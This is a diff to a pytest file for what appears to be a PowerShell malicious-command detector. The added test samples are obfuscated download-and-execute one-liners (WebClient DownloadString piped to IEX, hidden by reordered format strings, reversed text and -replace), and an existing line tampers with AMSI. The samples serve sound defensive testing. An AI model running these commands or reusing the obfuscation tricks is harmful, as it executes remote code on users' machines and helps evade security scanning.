@@ -9,6 +9,7 @@ from __future__ import annotations
 import base64
 import gzip
 import json
+import time
 from datetime import datetime, timedelta
 from pathlib import Path
 
@@ -132,6 +133,21 @@ INSTALL = (
 )
 OUTSIDE = INSTALL.replace("https://intranet.example.test", "https://downloads.example.net")
 FORMAT = "$p='{0}\\{1}' -f $env:ProgramData,'Agent'; if (Test-Path $p) { Get-ChildItem $p | Out-Null }"
+# The same download and run, with the words hidden by the format operator, a string read
+# back to front, and filler taken out by -replace.
+REORDERED = (
+    "$w=New-Object (\"{2}{0}{1}\" -f 'b','Client','Net.We');"
+    "$s=$w.(\"{1}{0}\" -f 'String','Download')('http://203.0.113.80/a.ps1');&(\"{1}{0}\" -f 'EX','I') $s"
+)
+FETCH = "$s=(New-Object Net.WebClient).DownloadString('http://203.0.113.80/a.ps1');"
+REVERSED = FETCH + "&('noisserpxE-ekovnI'[-1..-17] -join '') $s"
+REPLACED = FETCH + "&('IqqEzzX' -replace 'qq','' -replace 'zz','') $s"
+# Admin scripts use the same operators in plain ways: output built in order, a path with
+# its separators swapped by a regular expression, a name cleaned with .Replace().
+TIDY = (
+    "$n=(Get-ChildItem C:\\Logs).Count; Write-Output ('{0} of {1} logs' -f $n, 10);"
+    "$p='C:\\Logs\\app.log' -replace '\\\\','/'; $name='build-01'.Replace('-','_')"
+)
 
 
 @pytest.fixture(scope="module")
@@ -290,6 +306,15 @@ def test_deobfuscation_restores_split_words() -> None:
         (INSTALL.replace("https://", "http://"), "CcmExec.exe", ORG, ["downloads and runs code"]),
         (OUTSIDE, "CcmExec.exe", ORG, ["downloads and runs code"]),
         (FORMAT, "CcmExec.exe", ORG, []),
+        (
+            REORDERED,
+            "explorer.exe",
+            ORG,
+            ["downloads and runs code", "obfuscated with a word rebuilt from reordered pieces"],
+        ),
+        (REVERSED, "explorer.exe", ORG, ["downloads and runs code", "obfuscated with a string read back to front"]),
+        (REPLACED, "explorer.exe", ORG, ["downloads and runs code"]),
+        (TIDY, "explorer.exe", ORG, []),
         ("[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')", None, ORG, ["tampers with AMSI"]),
     ],
 )
@@ -310,6 +335,23 @@ def test_nested_payloads_that_do_not_decode_are_skipped() -> None:
     assert encoded_powershell_reasons(f"powershell -enc {_encode(broken)}", None) == [
         "decodes and runs a second payload"
     ]
+
+
+def test_deobfuscation_rebuilds_formatted_reversed_and_replaced_words() -> None:
+    assert "net.webclient" in deobfuscate_powershell(REORDERED).lower()
+    assert "invoke-expression" in deobfuscate_powershell(REVERSED).lower()
+    assert "'iex'" in deobfuscate_powershell(REPLACED).lower()
+    # A placeholder past the arguments given is left as written rather than guessed at.
+    assert deobfuscate_powershell("\"{1}{0}\" -f 'a'") == "\"{1}{0}\" -f 'a'"
+    # A regular expression in -replace is not run; its text could take unbounded time.
+    assert deobfuscate_powershell("'aaaa' -replace '(a+)+b',''") == "'aaaa' -replace '(a+)+b',''"
+
+
+def test_deobfuscation_of_a_long_quoted_script_is_quick() -> None:
+    script = ("'" + "x" * 150 + "' -f " + "'y'," * 30) * 1000 + '"' * 5000
+    started = time.monotonic()
+    deobfuscate_powershell(script)
+    assert time.monotonic() - started < 5
 
 
 def test_compressed_payload_expansion_is_capped() -> None:
